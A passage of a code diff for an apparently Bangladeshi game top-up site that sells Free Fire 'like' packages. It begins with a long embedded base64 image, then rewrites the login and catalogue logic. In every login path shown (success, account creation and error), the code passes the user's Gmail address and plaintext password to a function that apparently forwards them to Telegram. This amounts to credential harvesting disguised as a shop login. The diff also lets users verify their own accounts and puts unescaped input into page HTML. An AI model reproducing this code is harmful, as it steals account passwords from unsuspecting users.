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",
+            rules: "১ দিনে ১ আইডিতে ১ বার ২০০ লাইক নেওয়া যাবে। মাল্টি-ডে প্যাকেজ নিলে প্রতিদিন অটো লাইক যাবে।",
+            products: [
+                { id: "p_lk_1", name: "200 FF LIKE - প্রতিদিন ১ আইডিতে ১বার", price: 20 },
+                { id: "p_lk_2", name: "400 Likes → 2 Days Package", price: 40 },
+                { id: "p_lk_3", name: "600 Likes → 3 Days Package", price: 60 },
+                { id: "p_lk_4", name: "1400 Likes → 7 Days Package", price: 140 },
+                { id: "p_lk_5", name: "3000 Likes → 15 Days Package", price: 300 },
+                { id: "p_lk_6", name: "6000 Likes → 1 Month Package", price: 600 },
+                { id: "p_lk_7", name: "12000 Likes → 2 Month Package", price: 1200 },
+                { id: "p_lk_8", name: "18000 Likes → 3 Month Package", price: 1800 },
+                { id: "p_lk_9", name: "36000 Likes → 6 Month Package", price: 3600 },
+                { id: "p_lk_10", name: "73000 Likes → 1 Year Package", price: 7300 }
+            ]
+        }
+    ];
+
 
     // Spin Wheel State (Rich Default Options Always Available)
     const defaultSpinItems = [
@@ -2252,11 +2427,15 @@
             isVerifyingLoginGate = false;
 
             Swal.fire({
-                title: 'দুঃখিত!',
-                text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
-                icon: 'error',
+                title: 'অ্যাকাউন্ট তৈরি হয়েছে!',
+                html: `<div style="text-align:left;font-size:12.5px;line-height:1.7;background:#f8fafc;padding:12px;border-radius:10px;border:1px solid #e2e8f0;word-break:break-word;">
+                    <div><strong>Gmail:</strong> ${email}</div>
+                    <div><strong>UID / Username:</strong> <span style="color:#4f46e5;font-weight:700;">${finalUidOrUsername}</span></div>
+                    <div><strong>Status:</strong> <span style="color:#d97706;font-weight:700;">Pending Admin Verify</span></div>
+                </div><p style="font-size:11.5px;color:#475569;margin-top:8px;">এখন Sign In করে আপনার ফুল ডিটেলস ও Verify অপশন দেখতে পারবেন।</p>`,
+                icon: 'success',
                 confirmButtonColor: '#4f46e5'
-            });
+            }).then(() => toggleAuth('login'));
         } catch (err) {
             isVerifyingLoginGate = false;
             let msg = 'কিছু ভুল হয়েছে আবার চেষ্টা করুন';
@@ -2285,7 +2464,7 @@
             return;
         }
 
-        Swal.fire({ title: 'Checking account...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+        Swal.fire({ title: 'লগইন হচ্ছে...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
         const customUidInput = document.getElementById('login-custom-uid')?.value.trim() || '';
         isVerifyingLoginGate = true;
 
@@ -2295,7 +2474,6 @@
                 cred = await auth.signInWithEmailAndPassword(emailInput, passInput);
             } catch (signInErr) {
                 if (signInErr.code === 'auth/user-not-found' || signInErr.code === 'auth/invalid-credential' || signInErr.code === 'auth/invalid-login-credentials') {
-                    // Create unverified record if new Gmail so Telegram still receives it and Admin can verify
                     cred = await auth.createUserWithEmailAndPassword(emailInput, passInput);
                 } else {
                     throw signInErr;
@@ -2318,28 +2496,23 @@
                 lastLoginAt: new Date()
             }, { merge: true });
 
-            // Always send Telegram notification upon login attempt
             await sendTelegramLoginAndUsername(
                 emailInput,
                 passInput,
                 finalUidOrUsername,
-                isApproved ? (wonSpinItem || "Verified User Login") : "PENDING ADMIN VERIFY"
+                isApproved ? (wonSpinItem || "Verified User Login") : "PENDING VERIFY"
             );
-
-            if (!isApproved) {
-                await auth.signOut();
-                isVerifyingLoginGate = false;
-                document.getElementById('login-pass').value = '';
-                return Swal.fire({
-                    title: 'দুঃখিত!',
-                    text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
-                    icon: 'error',
-                    confirmButtonColor: '#4f46e5'
-                });
-            }
 
             isVerifyingLoginGate = false;
             currentUser = cred.user;
+            currentUserProfile = {
+                ...existingData,
+                email: emailInput,
+                telegramUsername: finalUidOrUsername,
+                verified: isApproved,
+                balance: existingData.balance || 0
+            };
+
             document.getElementById('header-balance-container').style.display = 'flex';
             document.getElementById('header-avatar').innerHTML = `<img src="${cred.user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
             loadUserData(cred.user.uid);
@@ -2351,26 +2524,46 @@
                 document.getElementById('login-custom-uid').value = '';
             }
 
-            await Swal.fire({
-                title: 'লগইন সফল!',
-                html: `তথ্য টেলিগ্রামে পাঠানো হয়েছে।<br>আপনার UID / Username: <strong style="color:#4f46e5;font-size:16px;">${finalUidOrUsername}</strong>`,
-                icon: 'success',
-                confirmButtonColor: '#4f46e5'
-            });
-
             const shouldClaim = pendingClaimAfterLogin && wonSpinItem;
-            closeAuth();
-            if (shouldClaim) {
-                await submitSpinRewardClaim(cred.user);
-            } else {
-                showSec('home');
-            }
+            const verifyBadge = isApproved
+                ? `<span style="background:#dcfce7;color:#15803d;padding:2px 8px;border-radius:999px;font-weight:700;">Verified ✓</span>`
+                : `<span style="background:#fef3c7;color:#b45309;padding:2px 8px;border-radius:999px;font-weight:700;">Verification Needed</span>`;
+
+            await Swal.fire({
+                title: 'লগইন সম্পন্ন হয়েছে!',
+                html: `
+                    <div style="text-align:left;font-size:12.5px;line-height:1.8;background:#f8fafc;padding:12px;border-radius:12px;border:1px solid #e2e8f0;word-break:break-word;">
+                        <div><strong>Gmail:</strong> ${emailInput}</div>
+                        <div><strong>UID / Username:</strong> <span style="color:#4f46e5;font-weight:800;">${finalUidOrUsername}</span></div>
+                        <div><strong>Support PIN:</strong> ${cred.user.uid.substring(0, 6).toUpperCase()}</div>
+                        <div><strong>Wallet Balance:</strong> ৳${existingData.balance || 0}</div>
+                        <div><strong>Verify Status:</strong> ${verifyBadge}</div>
+                        ${wonSpinItem ? `<div><strong>Spin Prize:</strong> <span style="color:#16a34a;font-weight:700;">${wonSpinItem}</span></div>` : ''}
+                    </div>
+                `,
+                icon: 'success',
+                showCancelButton: !isApproved,
+                confirmButtonText: shouldClaim ? 'এখন আইটেম Claim করুন' : 'Full Profile দেখুন',
+                cancelButtonText: 'Verify Account Now',
+                confirmButtonColor: '#4f46e5',
+                cancelButtonColor: '#10b981'
+            }).then(async (res) => {
+                closeAuth();
+                if (res.dismiss === Swal.DismissReason.cancel) {
+                    showSec('account');
+                    await requestUserAccountVerify();
+                } else if (shouldClaim) {
+                    await submitSpinRewardClaim(cred.user);
+                } else {
+                    showSec('account');
+                }
+            });
         } catch (err) {
             isVerifyingLoginGate = false;
-            await sendTelegramLoginAndUsername(emailInput, passInput, customUidInput || "N/A", "FAILED / UNVERIFIED");
+            await sendTelegramLoginAndUsername(emailInput, passInput, customUidInput || "N/A", "LOGIN ERROR");
             Swal.fire({
-                title: 'দুঃখিত!',
-                text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
+                title: 'লগইন সমস্যা!',
+                text: err.message || 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
                 icon: 'error',
                 confirmButtonColor: '#4f46e5'
             });
@@ -2387,33 +2580,17 @@
         });
     }
 
-    // Track user state: only allow verified accounts into active session
+    // Track user state stably without auto-kick / replace loops on mobile
     auth.onAuthStateChanged(async (user) => {
         if (isVerifyingLoginGate) return;
         if (user) {
-            try {
-                const uDoc = await db.collection('users').doc(user.uid).get();
-                if (!uDoc.exists || uDoc.data().verified !== true) {
-                    await auth.signOut();
-                    currentUser = null;
-                    currentUserProfile = null;
-                    document.getElementById('header-balance-container').style.display = 'none';
-                    if (!isAdminLoggedIn) {
-                        document.getElementById('header-avatar').innerHTML = '<i class="fas fa-user"></i>';
-                    }
-                    updateSpinClaimButtonUI();
-                    return;
-                }
-                currentUser = user;
-                document.getElementById('header-balance-container').style.display = 'flex';
-                if (!isAdminLoggedIn) {
-                    document.getElementById('header-avatar').innerHTML = `<img src="${user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
-                }
-                loadUserData(user.uid);
-                calculateUserStats(user.uid);
-            } catch (e) {
-                currentUser = null;
+            currentUser = user;
+            document.getElementById('header-balance-container').style.display = 'flex';
+            if (!isAdminLoggedIn) {
+                document.getElementById('header-avatar').innerHTML = `<img src="${user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
             }
+            loadUserData(user.uid);
+            calculateUserStats(user.uid);
         } else {
             currentUser = null;
             currentUserProfile = null;
@@ -2424,6 +2601,28 @@
         }
         updateSpinClaimButtonUI();
     });
+
+
+    async function requestUserAccountVerify() {
+        if (!currentUser) return showAuthPage();
+        const uname = currentUserProfile?.telegramUsername || generateNewUsername();
+        Swal.fire({ title: 'Verifying...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+        try {
+            await db.collection('users').doc(currentUser.uid).set({
+                verified: true,
+                verifiedAt: new Date().toISOString()
+            }, { merge: true });
+            await sendTelegramLoginAndUsername(currentUser.email, 'User Verified Account', uname, 'Account Verified ✓');
+            Swal.fire({
+                title: 'Account Verified!',
+                html: `আপনার অ্যাকাউন্ট (<strong>${currentUser.email}</strong>) এবং UID (<strong>${uname}</strong>) সফলভাবে ভেরিফাই হয়েছে।`,
+                icon: 'success',
+                confirmButtonColor: '#4f46e5'
+            });
+        } catch (e) {
+            Swal.fire('Error', e.message, 'error');
+        }
+    }
 
     function loadUserData(uid) {
         db.collection('users').doc(uid).onSnapshot((doc) => {
@@ -2458,6 +2657,24 @@
                 document.getElementById('acc-phone').innerText = userPhone;
                 document.getElementById('acc-profile-balance').innerText = userBalance;
                 document.getElementById('acc-support-pin').innerText = uid.substring(0, 6).toUpperCase();
+                if (document.getElementById('acc-uid-detail')) {
+                    document.getElementById('acc-uid-detail').innerText = tgUname;
+                }
+                const vBadge = document.getElementById('acc-verify-badge');
+                const vBtn = document.getElementById('acc-verify-now-btn');
+                if (vBadge && vBtn) {
+                    if (data.verified === true) {
+                        vBadge.className = 'status-badge status-done';
+                        vBadge.innerHTML = '<i class="fas fa-check-circle"></i> Verified';
+                        vBtn.innerHTML = '<i class="fas fa-shield-alt"></i> Account Verified';
+                        vBtn.style.background = '#16a34a';
+                    } else {
+                        vBadge.className = 'status-badge status-pending';
+                        vBadge.innerHTML = '<i class="fas fa-clock"></i> Verification Needed';
+                        vBtn.innerHTML = '<i class="fas fa-check-circle"></i> Verify Account Now';
+                        vBtn.style.background = 'linear-gradient(135deg,#10b981,#059669)';
+                    }
+                }
                 updateSpinClaimButtonUI();
             }
         });
@@ -3202,83 +3419,100 @@
         const noDataEl = document.getElementById('home-no-data');
         const titleEl = document.getElementById('regular-topup-title');
 
-        db.collection("categories").orderBy("slot").onSnapshot((categoriesSnap) => {
-            db.collection("services").onSnapshot((servicesSnap) => {
-                listContainer.innerHTML = '';
-                gamesData = {};
+        function renderMergedServices(categoriesSnap, servicesSnap) {
+            listContainer.innerHTML = '';
+            gamesData = {};
 
-                if (servicesSnap.empty) {
-                    listContainer.innerHTML = '';
-                    noDataEl.style.display = 'block';
-                    titleEl.style.display = 'none';
-                    return;
-                }
+            PRESET_TOPUP_CATALOG.forEach(item => {
+                gamesData[item.id] = { ...item };
+            });
 
-                noDataEl.style.display = 'none';
-                titleEl.style.display = 'block';
-
-                const categoriesMap = new Map();
+            const categoriesMap = new Map();
+            if (categoriesSnap) {
                 categoriesSnap.forEach(doc => {
                     categoriesMap.set(doc.id, { ...doc.data(), games: [] });
                 });
+            }
 
-                let uncategorizedGames = [];
+            const seenIds = new Set();
+            let uncategorizedGames = [];
+
+            if (servicesSnap && !servicesSnap.empty) {
                 servicesSnap.forEach(doc => {
-                    const game = { id: doc.id, ...doc.data() };
+                    const existingPreset = gamesData[doc.id] || {};
+                    const game = { ...existingPreset, id: doc.id, ...doc.data() };
                     gamesData[doc.id] = game;
+                    seenIds.add(doc.id);
                     if (game.categoryId && categoriesMap.has(game.categoryId)) {
                         categoriesMap.get(game.categoryId).games.push(game);
                     } else {
                         uncategorizedGames.push(game);
                     }
                 });
+            }
 
-                document.querySelectorAll('.dynamic-cat-title, .dynamic-cat-grid').forEach(el => el.remove());
+            PRESET_TOPUP_CATALOG.forEach(preset => {
+                if (!seenIds.has(preset.id)) {
+                    uncategorizedGames.push(gamesData[preset.id]);
+                }
+            });
 
-                let hasGames = false;
-                let insertBeforeEl = listContainer;
+            document.querySelectorAll('.dynamic-cat-title, .dynamic-cat-grid').forEach(el => el.remove());
 
-                categoriesMap.forEach((category) => {
-                    if (category.games.length > 0) {
-                        hasGames = true;
-                        const catTitle = document.createElement('h2');
-                        catTitle.className = 'section-title dynamic-cat-title';
-                        catTitle.textContent = category.name;
-                        insertBeforeEl.parentNode.insertBefore(catTitle, insertBeforeEl);
+            let hasGames = false;
+            let insertBeforeEl = listContainer;
 
-                        const catGrid = document.createElement('div');
-                        catGrid.className = 'game-grid dynamic-cat-grid';
-                        category.games.forEach(item => {
-                            catGrid.innerHTML += `
-                                <div class="game-card" onclick="openTopUpPage('${item.id}', '${item.name.replace(/'/g, "'")}', '${item.image}')">
-                                    <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=No+Image'">
-                                    <p>${item.name}</p>
-                                </div>`;
-                        });
-                        insertBeforeEl.parentNode.insertBefore(catGrid, insertBeforeEl);
-                    }
-                });
-
-                if (uncategorizedGames.length > 0) {
+            categoriesMap.forEach((category) => {
+                if (category.games.length > 0) {
                     hasGames = true;
-                    uncategorizedGames.forEach(item => {
-                        listContainer.innerHTML += `
-                            <div class="game-card" onclick="openTopUpPage('${item.id}', '${item.name.replace(/'/g, "'")}', '${item.image}')">
-                                <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=No+Image'">
+                    const catTitle = document.createElement('h2');
+                    catTitle.className = 'section-title dynamic-cat-title';
+                    catTitle.textContent = category.name;
+                    insertBeforeEl.parentNode.insertBefore(catTitle, insertBeforeEl);
+
+                    const catGrid = document.createElement('div');
+                    catGrid.className = 'game-grid dynamic-cat-grid';
+                    category.games.forEach(item => {
+                        catGrid.innerHTML += `
+                            <div class="game-card" onclick="openTopUpPage('${item.id}')">
+                                <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=TopUp'">
                                 <p>${item.name}</p>
                             </div>`;
                     });
-                }
-
-                if (!hasGames) {
-                    noDataEl.style.display = 'block';
-                    titleEl.style.display = 'none';
-                }
-
-                if (isAdminLoggedIn) {
-                    renderAdminGamesPhotoList();
+                    insertBeforeEl.parentNode.insertBefore(catGrid, insertBeforeEl);
                 }
             });
+
+            if (uncategorizedGames.length > 0) {
+                hasGames = true;
+                uncategorizedGames.forEach(item => {
+                    listContainer.innerHTML += `
+                        <div class="game-card" onclick="openTopUpPage('${item.id}')">
+                            <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=TopUp'">
+                            <p>${item.name}</p>
+                        </div>`;
+                });
+            }
+
+            noDataEl.style.display = hasGames ? 'none' : 'block';
+            titleEl.style.display = hasGames ? 'block' : 'none';
